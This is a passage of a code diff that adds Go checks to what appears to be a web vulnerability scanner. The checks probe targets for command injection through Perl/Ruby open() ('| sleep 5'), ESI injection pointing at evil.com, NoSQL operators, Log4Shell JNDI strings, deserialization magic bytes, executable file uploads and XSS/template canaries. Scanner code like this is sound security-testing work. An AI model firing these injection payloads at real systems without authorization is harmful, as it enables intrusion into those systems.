+		elapsed = time.Since(start)
+		if err == nil && elapsed > 4500*time.Millisecond && elapsed > baseline+3*time.Second {
+			return []Finding{{
+				CheckName:   "perl-open",
+				Severity:    SeverityCritical,
+				URL:         target,
+				Parameter:   param + " (POST body)",
+				Payload:     payload,
+				Evidence:    fmt.Sprintf("Response delayed by %v", elapsed.Round(time.Millisecond)),
+				Description: "Perl open() injection via POST: pipe character triggers command execution",
+			}}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkRubyOpen(target string, client *http.Client) []Finding {
+	payload := "| sleep 5"
+	params := []string{"file", "path"}
+
+	baseStart := time.Now()
+	doGet(client, target)
+	baseline := time.Since(baseStart)
+
+	for _, param := range params {
+		testURL := injectParam(target, param, payload)
+		start := time.Now()
+		_, _, err := doGet(client, testURL)
+		elapsed := time.Since(start)
+		if err == nil && elapsed > 4500*time.Millisecond && elapsed > baseline+3*time.Second {
+			confirmURL := injectParam(target, param, "| sleep 10")
+			start2 := time.Now()
+			_, _, err2 := doGet(client, confirmURL)
+			elapsed2 := time.Since(start2)
+			if err2 == nil && elapsed2 > 9*time.Second {
+				return []Finding{{
+					CheckName:   "ruby-open",
+					Severity:    SeverityCritical,
+					URL:         testURL,
+					Parameter:   param,
+					Payload:     payload,
+					Evidence:    fmt.Sprintf("Confirmed: sleep 5 = %v, sleep 10 = %v", elapsed.Round(time.Millisecond), elapsed2.Round(time.Millisecond)),
+					Description: "Ruby open() injection: pipe with space triggers command execution via Ruby's Kernel#open",
+				}}
+			}
+		}
+	}
+	return nil
+}
+
+// --- Additional Vulnerability Checks ---
+
+func (s *Scanner) checkESIInjection(target string, client *http.Client) []Finding {
+	payload := `<esi:include src="http://evil.com"/>`
+	params := []string{"q", "search", "input", "content"}
+	for _, param := range params {
+		testURL := injectParam(target, param, payload)
+		body, _, err := doGet(client, testURL)
+		if err != nil {
+			continue
+		}
+		if strings.Contains(body, payload) || strings.Contains(body, "<esi:") {
+			return []Finding{{
+				CheckName:   "esi-injection",
+				Severity:    SeverityHigh,
+				URL:         testURL,
+				Parameter:   param,
+				Payload:     payload,
+				Evidence:    "ESI tag reflected or processed in response",
+				Description: "Edge Side Include injection: ESI tags processed by edge server enabling SSRF and XSS",
+			}}
+		}
+		lower := strings.ToLower(body)
+		if strings.Contains(lower, "esi") && (strings.Contains(lower, "error") || strings.Contains(lower, "invalid")) {
+			return []Finding{{
+				CheckName:   "esi-injection",
+				Severity:    SeverityMedium,
+				URL:         testURL,
+				Parameter:   param,
+				Payload:     payload,
+				Evidence:    "ESI-related error in response",
+				Description: "Potential ESI injection: server recognizes ESI tags indicating edge processing capability",
+			}}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkNoSQLi(target string, client *http.Client) []Finding {
+	type nosqlPayload struct {
+		value string
+		desc  string
+	}
+	payloads := []nosqlPayload{
+		{`{"$gt":""}`, "MongoDB $gt operator"},
+		{`[$ne]=1`, "MongoDB $ne array injection"},
+		{`|| '1'=='1`, "JavaScript expression injection"},
+	}
+	params := []string{"id", "username", "q", "search"}
+
+	baseBody, _, _ := doGet(client, target)
+
+	for _, param := range params {
+		for _, p := range payloads {
+			testURL := injectParam(target, param, p.value)
+			body, _, err := doGet(client, testURL)
+			if err != nil {
+				continue
+			}
+			if body != baseBody && len(body) > 10 {
+				lower := strings.ToLower(body)
+				if strings.Contains(lower, "mongo") || strings.Contains(lower, "bson") ||
+					len(body)-len(baseBody) > 100 || len(body)-len(baseBody) < -100 {
+					return []Finding{{
+						CheckName:   "nosql-injection",
+						Severity:    SeverityHigh,
+						URL:         testURL,
+						Parameter:   param,
+						Payload:     p.value,
+						Evidence:    fmt.Sprintf("Response differs: %s (%d vs %d bytes)", p.desc, len(body), len(baseBody)),
+						Description: "NoSQL injection: application query manipulated via NoSQL operator injection",
+					}}
+				}
+			}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
+	var oobDomain string
+	hasOOB := s.OOBClient != nil && s.OOBClient.Registered()
+	if hasOOB {
+		oobDomain = s.OOBClient.GeneratePayload("dns")
+	}
+
+	jndiPayload := "${jndi:ldap://127.0.0.1/test}"
+	if hasOOB && oobDomain != "" {
+		jndiPayload = fmt.Sprintf("${jndi:ldap://%s/test}", oobDomain)
+	}
+
+	headerNames := []string{"User-Agent", "X-Forwarded-For", "Referer", "X-Api-Version"}
+	for _, header := range headerNames {
+		req, err := http.NewRequest("GET", target, nil)
+		if err != nil {
+			continue
+		}
+		req.Header.Set(header, jndiPayload)
+		resp, err := client.Do(req)
+		if err != nil {
+			continue
+		}
+		bodyBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
+		resp.Body.Close()
+		body := string(bodyBytes)
+		lower := strings.ToLower(body)
+		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") ||
+			strings.Contains(lower, "log4j") || strings.Contains(lower, "classnotfound") {
+			return []Finding{{
+				CheckName:   "log4shell",
+				Severity:    SeverityCritical,
+				URL:         target,
+				Payload:     header + ": " + jndiPayload,
+				Evidence:    "Log4j/JNDI related string in response",
+				Description: "Log4Shell (CVE-2021-44228): JNDI lookup injection via Log4j enables remote code execution",
+			}}
+		}
+	}
+
+	params := []string{"q", "search", "username"}
+	for _, param := range params {
+		testURL := injectParam(target, param, jndiPayload)
+		body, _, err := doGet(client, testURL)
+		if err != nil {
+			continue
+		}
+		lower := strings.ToLower(body)
+		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") || strings.Contains(lower, "log4j") {
+			return []Finding{{
+				CheckName:   "log4shell",
+				Severity:    SeverityCritical,
+				URL:         testURL,
+				Parameter:   param,
+				Payload:     jndiPayload,
+				Evidence:    "Log4j/JNDI related string in response",
+				Description: "Log4Shell (CVE-2021-44228): JNDI lookup injection via query parameter enables remote code execution",
+			}}
+		}
+	}
+
+	postBody := injectBodyParam(nil, "username", jndiPayload)
+	body, _, err := doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil {
+		lower := strings.ToLower(body)
+		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") || strings.Contains(lower, "log4j") {
+			return []Finding{{
+				CheckName:   "log4shell",
+				Severity:    SeverityCritical,
+				URL:         target,
+				Parameter:   "username (POST body)",
+				Payload:     jndiPayload,
+				Evidence:    "Log4j/JNDI related string in response",
+				Description: "Log4Shell (CVE-2021-44228): JNDI lookup injection via POST body enables remote code execution",
+			}}
+		}
+	}
+
+	if hasOOB {
+		time.Sleep(5 * time.Second)
+		interactions, pollErr := s.OOBClient.Poll()
+		if pollErr == nil && len(interactions) > 0 {
+			return []Finding{{
+				CheckName:   "log4shell",
+				Severity:    SeverityCritical,
+				URL:         target,
+				Payload:     jndiPayload,
+				Evidence:    fmt.Sprintf("OOB DNS interaction received from %s", interactions[0].RemoteAddress),
+				Description: "Log4Shell (CVE-2021-44228) confirmed via OOB: JNDI lookup triggered DNS callback",
+			}}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkDeserialization(target string, client *http.Client) []Finding {
+	type deserPayload struct {
+		body        string
+		contentType string
+		indicators  []string
+		desc        string
+	}
+	payloads := []deserPayload{
+		{
+			body:        "\xac\xed\x00\x05sr\x00\x04Test",
+			contentType: "application/octet-stream",
+			indicators:  []string{"ClassNotFoundException", "InvalidClassException", "java.io.", "ObjectInputStream"},
+			desc:        "Java deserialization magic bytes",
+		},
+		{
+			body:        `O:4:"Test":0:{}`,
+			contentType: "application/x-www-form-urlencoded",
+			indicators:  []string{"unserialize()", "__wakeup", "allowed classes", "unserialize"},
+			desc:        "PHP object deserialization",
+		},
+	}
+
+	for _, p := range payloads {
+		body, _, err := doPost(client, target, p.contentType, p.body)
+		if err != nil {
+			continue
+		}
+		lower := strings.ToLower(body)
+		for _, ind := range p.indicators {
+			if strings.Contains(lower, strings.ToLower(ind)) {
+				return []Finding{{
+					CheckName:   "deserialization",
+					Severity:    SeverityCritical,
+					URL:         target,
+					Payload:     p.desc,
+					Evidence:    "Deserialization indicator: " + ind,
+					Description: "Insecure deserialization: application processes serialized objects enabling potential remote code execution",
+				}}
+			}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkFileUpload(target string, client *http.Client) []Finding {
+	marker := "proteus-upload-test-7f3a"
+	extensions := []string{".php", ".jsp", ".aspx"}
+
+	for _, ext := range extensions {
+		var buf bytes.Buffer
+		writer := multipart.NewWriter(&buf)
+		part, err := writer.CreateFormFile("file", "test"+ext)
+		if err != nil {
+			continue
+		}
+		part.Write([]byte("<?proteus " + marker + " ?>"))
+		writer.Close()
+
+		req, err := http.NewRequest("POST", target, &buf)
+		if err != nil {
+			continue
+		}
+		req.Header.Set("Content-Type", writer.FormDataContentType())
+		resp, err := client.Do(req)
+		if err != nil {
+			continue
+		}
+		bodyBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
+		resp.Body.Close()
+		body := string(bodyBytes)
+
+		if strings.Contains(body, marker) {
+			return []Finding{{
+				CheckName:   "file-upload",
+				Severity:    SeverityHigh,
+				URL:         target,
+				Payload:     "test" + ext,
+				Evidence:    "Upload marker reflected in response",
+				Description: "Dangerous file upload: server accepts executable file extensions without validation",
+			}}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkStoredXSSProbe(target string, client *http.Client) []Finding {
+	canary := fmt.Sprintf("<proteus-xss-%d>", time.Now().UnixNano()%100000)
+	params := []string{"name", "comment", "title", "message", "body", "content", "description", "feedback"}
+
+	for _, param := range params {
+		postBody := injectBodyParam(nil, param, canary)
+		doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	}
+
+	body, _, err := doGet(client, target)
+	if err != nil {
+		return nil
+	}
+	if strings.Contains(body, canary) {
+		return []Finding{{
+			CheckName:   "stored-xss-probe",
+			Severity:    SeverityHigh,
+			URL:         target,
+			Payload:     canary,
+			Evidence:    "Canary tag found unencoded in subsequent GET response",
+			Description: "Stored XSS indicator: injected HTML tag persisted and reflected without encoding",
+		}}
+	}
+	return nil
+}
+
+func (s *Scanner) checkSuspectTransform(target string, client *http.Client) []Finding {
+	type transformProbe struct {
+		input    string
+		expected string
+		desc     string
+	}
+	probes := []transformProbe{
+		{"7*7", "49", "arithmetic evaluation"},
+		{"{{7*7}}", "49", "template expression evaluation"},
+		{`\u0041`, "A", "unicode escape processing"},
+		{"zx%23%3Cq%3Ezy", "zx#<q>zy", "URL decode and reflect"},
+	}
+	params := []string{"q", "search", "input", "name"}
+
+	for _, param := range params {
+		for _, probe := range probes {
+			testURL := injectParam(target, param, probe.input)
+			body, _, err := doGet(client, testURL)
+			if err != nil {
+				continue
+			}
+			if strings.Contains(body, probe.expected) && !strings.Contains(body, probe.input) {
+				return []Finding{{
+					CheckName:   "suspect-transform",
+					Severity:    SeverityMedium,
+					URL:         testURL,
+					Parameter:   param,
+					Payload:     probe.input,
+					Evidence:    fmt.Sprintf("Input %q transformed to %q: %s", probe.input, probe.expected, probe.desc),
+					Description: "Suspect input transformation detected: server evaluates or transforms input suggesting code execution or template injection",
+				}}
+			}
+		}
 	}
 	return nil
 }
